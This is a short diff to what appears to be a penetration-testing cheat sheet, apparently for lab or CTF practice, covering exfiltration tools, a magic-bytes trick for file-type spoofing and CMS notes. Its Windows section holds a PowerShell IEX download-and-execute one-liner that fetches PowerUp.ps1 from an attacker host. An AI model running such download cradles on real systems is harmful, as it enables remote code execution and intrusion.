@@ -1,18 +1,19 @@
 __Exfiltration__
 ```
-> wget
-> curl
-> base64 encode file, copy contents, then paste where needed
+wget
+curl
+base64 encode file, copy contents, then paste where needed
 ```
 __Windows MISC__
-```sh
+```
 Windows powershell version of wget ex >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
 Full command to download and run file >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1') | powershell -noprofile -
 ```
 
 __Linux MISC__
->>Linux uses "magic bytes", which are the first few bytes in a file, to determine the file type. Useful for changing the mime type
-
+```
+Linux uses "magic bytes", which are the first few bytes in a file, to determine the file type. Useful for changing the mime type
+```
 __CMS Info__
 ```sh
 Drupal
